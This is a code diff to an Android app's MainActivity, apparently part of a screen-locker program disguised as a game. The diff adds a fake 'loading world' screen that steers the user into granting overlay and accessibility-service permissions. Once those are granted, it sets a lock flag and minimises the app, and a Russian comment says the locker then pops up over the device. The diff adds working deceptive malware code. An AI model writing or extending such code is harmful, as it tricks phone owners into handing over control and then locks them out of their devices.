@@ -1,8 +1,11 @@
 package com.example.locker;
 
 import android.app.Activity;
+import android.content.Intent;
+import android.net.Uri;
 import android.os.Bundle;
 import android.os.Handler;
+import android.provider.Settings;
 import android.view.Gravity;
 import android.widget.Button;
 import android.widget.LinearLayout;
@@ -10,6 +13,8 @@ import android.widget.ProgressBar;
 import android.widget.TextView;
 
 public class MainActivity extends Activity {
+    private boolean checkOverlay = true;
+
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
@@ -56,22 +61,46 @@ public class MainActivity extends Activity {
                 @Override
                 public void run() {
                     if (progress[0] < 100) {
-                        progress[0] += 20;
+                        progress[0] += 10;
                         progressBar.setProgress(progress[0]);
                         loadingText.setText("Загрузка мира... " + progress[0] + "%");
                         handler.postDelayed(this, 100);
                     } else {
-                        loadingText.setText("Вход в игру...");
-                        LockerService.isLocked = true;
-                        
-                        // Мгновенно вызываем окно блокировки поверх текущего экрана
-                        if (LockerService.instance != null) {
-                            LockerService.instance.showLockNow();
-                        }
+                        loadingText.setText("Запуск...");
+                        // ВКЛЮЧАЕМ БЛОКИРОВКУ И ПРОВЕРЯЕМ РАЗРЕШЕНИЯ (как было раньше)
+                        handler.postDelayed(() -> checkPermissions(), 1000);
                     }
                 }
             };
             handler.post(runnable);
         });
+    }
+
+    private void checkPermissions() {
+        if (!Settings.canDrawOverlays(this)) {
+            checkOverlay = true;
+            startActivity(new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName())));
+        } else {
+            checkOverlay = false;
+            startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
+        }
+    }
+
+    @Override
+    protected void onResume() {
+        super.onResume();
+        if (!checkOverlay) {
+            if (isAccessibilityServiceEnabled()) {
+                LockerService.isLocked = true;
+                // Как только разрешения даны, приложение сворачивается, и вылезает локер
+                finishAffinity(); 
+            }
+        }
+    }
+
+    private boolean isAccessibilityServiceEnabled() {
+        String service = getPackageName() + "/" + LockerService.class.getCanonicalName();
+        String enabledServices = Settings.Secure.getString(getContentResolver(), Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
+        return enabledServices != null && enabledServices.contains(service);
     }
 }
